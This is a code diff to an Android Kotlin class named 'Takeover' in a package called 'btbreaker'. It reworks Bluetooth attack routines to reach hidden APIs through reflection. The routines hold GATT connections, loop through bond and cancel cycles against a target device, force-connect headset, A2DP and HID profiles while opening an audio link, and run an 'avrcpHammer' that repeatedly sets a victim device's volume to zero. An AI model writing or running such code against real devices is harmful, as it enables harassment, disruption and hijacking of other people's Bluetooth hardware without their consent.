@@ -1,18 +1,13 @@
 package com.venice.btbreaker
 
 import android.annotation.SuppressLint
-import android.bluetooth.BluetoothA2dp
-import android.bluetooth.BluetoothAvrcpController
 import android.bluetooth.BluetoothDevice
 import android.bluetooth.BluetoothGatt
 import android.bluetooth.BluetoothGattCallback
-import android.bluetooth.BluetoothHeadset
-import android.bluetooth.BluetoothHidHost
 import android.bluetooth.BluetoothManager
 import android.bluetooth.BluetoothProfile
 import android.bluetooth.BluetoothSocket
 import android.content.Context
-import android.os.Build
 import kotlinx.coroutines.CompletableDeferred
 import kotlinx.coroutines.Dispatchers
 import kotlinx.coroutines.delay
@@ -26,16 +21,54 @@ class Takeover(private val ctx: Context) {
 
     companion object {
         val SPP: UUID = UUID.fromString("00001101-0000-1000-8000-00805F9B34FB")
-        val HFP: UUID = UUID.fromString("0000111E-0000-1000-8000-00805F9B34FB")
-        val PBAP: UUID = UUID.fromString("0000112F-0000-1000-8000-00805F9B34FB")
-        val MAP: UUID = UUID.fromString("00001132-0000-1000-8000-00805F9B34FB")
-        val OPP: UUID = UUID.fromString("00001105-0000-1000-8000-00805F9B34FB")
         private const val MAX_HOLDS = 8
+        private const val P_AVRCP = 17
+        private const val TRANSPORT_LE = 2
+        private const val TRANSPORT_BR = 1
+        private const val BOND_BONDING = 11
     }
 
     private val holds = HashMap<String, BluetoothGatt>()
     private val adapter get() =
         (ctx.getSystemService(Context.BLUETOOTH_SERVICE) as BluetoothManager).adapter
+
+    // ------------------------------------------------------------- helpers
+
+    private fun refreshGatt(g: BluetoothGatt) =
+        runCatching { BluetoothGatt::class.java.getMethod("refresh").invoke(g) }
+
+    private fun connectLe(device: BluetoothDevice, cb: BluetoothGattCallback): BluetoothGatt? =
+        runCatching {
+            BluetoothDevice::class.java.getMethod(
+                "connectGatt", Context::class.java, Boolean::class.javaPrimitiveType,
+                BluetoothGattCallback::class.java, Int::class.javaPrimitiveType
+            ).invoke(device, ctx, false, cb, TRANSPORT_LE) as BluetoothGatt
+        }.getOrNull()
+
+    private fun createBond(device: BluetoothDevice, transport: Int): Boolean = runCatching {
+        BluetoothDevice::class.java
+            .getMethod("createBond", Int::class.javaPrimitiveType)
+            .invoke(device, transport) as Boolean
+    }.getOrDefault(false)
+
+    private fun profileConnect(proxy: BluetoothProfile, device: BluetoothDevice): Boolean = runCatching {
+        proxy.javaClass.getMethod("connect", BluetoothDevice::class.java)
+            .invoke(proxy, device) as? Boolean ?: false
+    }.getOrDefault(false)
+
+    private fun startSco(proxy: BluetoothProfile) = runCatching {
+        proxy.javaClass.getMethod("startScoUsingVirtualVoiceCall").invoke(proxy)
+    }
+
+    private fun volumeZero(proxy: BluetoothProfile, device: BluetoothDevice) = runCatching {
+        proxy.javaClass.getMethod(
+            "setAbsoluteVolume", BluetoothDevice::class.java, Int::class.javaPrimitiveType
+        ).invoke(proxy, device, 0)
+    }
+
+    private fun bondState(device: BluetoothDevice): Int =
+        runCatching { BluetoothDevice::class.java.getMethod("getBondState").invoke(device) as Int }
+            .getOrDefault(10)
 
     // ------------------------------------------------------------- page
 
@@ -97,13 +130,16 @@ class Takeover(private val ctx: Context) {
         var gatt: BluetoothGatt? = null
 
         worker.run(RadioWorker.P_NORMAL) {
-            gatt = device.connectGatt(ctx, false, object : BluetoothGattCallback() {
+            val cb = object : BluetoothGattCallback() {
                 override fun onConnectionStateChange(g: BluetoothGatt, status: Int, newState: Int) {
                     if (newState == BluetoothProfile.STATE_CONNECTED) {
-                        runCatching { g.refresh() }
-                        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
-                            runCatching { g.requestConnectionPriority(BluetoothGatt.CONNECTION_PRIORITY_HIGH) }
-                            runCatching { g.setPreferredPhy(BluetoothDevice.PHY_LE_2M, BluetoothDevice.PHY_LE_2M, 0) }
+                        refreshGatt(g)
+                        runCatching { g.requestConnectionPriority(BluetoothGatt.CONNECTION_PRIORITY_HIGH) }
+                        runCatching {
+                            g.javaClass.getMethod(
+                                "setPreferredPhy", Int::class.javaPrimitiveType,
+                                Int::class.javaPrimitiveType, Int::class.javaPrimitiveType
+                            ).invoke(g, TRANSPORT_LE, TRANSPORT_LE, 0)
                         }
                         runCatching { g.discoverServices() }
                     } else {
@@ -119,7 +155,8 @@ class Takeover(private val ctx: Context) {
                     } }
                     gate.complete(LinkResult.Ok("${g.services.size}svc/${chars}ch"))
                 }
-            }, BluetoothDevice.TRANSPORT_LE)
+            }
+            gatt = connectLe(device, cb)
         }
 
         val result = withTimeoutOrNull(5_000) { gate.await() } ?: LinkResult.Timeout
@@ -156,15 +193,9 @@ class Takeover(private val ctx: Context) {
         var reached = 0
         for (i in 0 until cycles) {
             val bonding = worker.run(RadioWorker.P_NORMAL) {
-                val ok = if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.TIRAMISU) {
-                    runCatching {
-                        device.createBond(if (i % 2 == 0) BluetoothDevice.TRANSPORT_BR_EDR else BluetoothDevice.TRANSPORT_LE)
-                    }.getOrDefault(false)
-                } else {
-                    runCatching { device.createBond() }.getOrDefault(false)
-                }
+                val ok = createBond(device, if (i % 2 == 0) TRANSPORT_BR else TRANSPORT_LE)
                 if (!ok) false else withTimeoutOrNull(3_000) {
-                    while (device.bondState != BluetoothDevice.BOND_BONDING) delay(35)
+                    while (bondState(device) != BOND_BONDING) delay(35)
                     true
                 } == true
             }
@@ -174,12 +205,14 @@ class Takeover(private val ctx: Context) {
             }
 
             worker.run(RadioWorker.P_NORMAL) {
-                runCatching { device.cancelBondProcess() }
+                runCatching {
+                    BluetoothDevice::class.java.getMethod("cancelBondProcess").invoke(device)
+                }
                 if (i < cycles - 1) {
                     withTimeoutOrNull(1_000) {
-                        while (device.bondState == BluetoothDevice.BOND_BONDING) delay(35)
+                        while (bondState(device) == BOND_BONDING) delay(35)
                     }
-                    runCatching { device.removeBond() }
+                    runCatching { BluetoothDevice::class.java.getMethod("removeBond").invoke(device) }
                     delay(120)
                 }
             }
@@ -211,21 +244,11 @@ class Takeover(private val ctx: Context) {
             val proxy = withTimeoutOrNull(3_000) { openProxy(p) } ?: continue
             opened += p to proxy
 
-            val ok = runCatching {
-                when (proxy) {
-                    is BluetoothHeadset -> {
-                        proxy.connect(device)
-                        if (p == BluetoothProfile.HEADSET && Build.VERSION.SDK_INT >= Build.VERSION_CODES.S) {
-                            runCatching { proxy.startScoUsingVirtualVoiceCall() }
-                        }
-                        true
-                    }
-                    is BluetoothA2dp -> proxy.connect(device)
-                    is BluetoothHidHost -> proxy.connect(device)
-                    else -> false
-                }
-            }.getOrDefault(false)
-            if (ok) held++
+            val ok = profileConnect(proxy, device)
+            if (ok) {
+                held++
+                if (p == BluetoothProfile.HEADSET) startSco(proxy)
+            }
         }
 
         if (held > 0) delay(2_200)
@@ -252,17 +275,15 @@ class Takeover(private val ctx: Context) {
 
     @SuppressLint("MissingPermission")
     suspend fun avrcpHammer(device: BluetoothDevice): LinkResult {
-        if (Build.VERSION.SDK_INT < Build.VERSION_CODES.R) return LinkResult.Unsupported
-        val proxy = withTimeoutOrNull(3_000) { openProxy(BluetoothProfile.AVRCP_CONTROLLER) }
-            as? BluetoothAvrcpController ?: return LinkResult.Unsupported
+        val proxy = withTimeoutOrNull(3_000) { openProxy(P_AVRCP) } ?: return LinkResult.Unsupported
         return try {
             repeat(3) {
-                runCatching { proxy.setAbsoluteVolume(device, 0) }
+                volumeZero(proxy, device)
                 delay(220)
             }
             LinkResult.Ok("avrcp vol0")
         } finally {
-            runCatching { adapter.closeProfileProxy(BluetoothProfile.AVRCP_CONTROLLER, proxy) }
+            runCatching { adapter.closeProfileProxy(P_AVRCP, proxy) }
         }
     }
 }
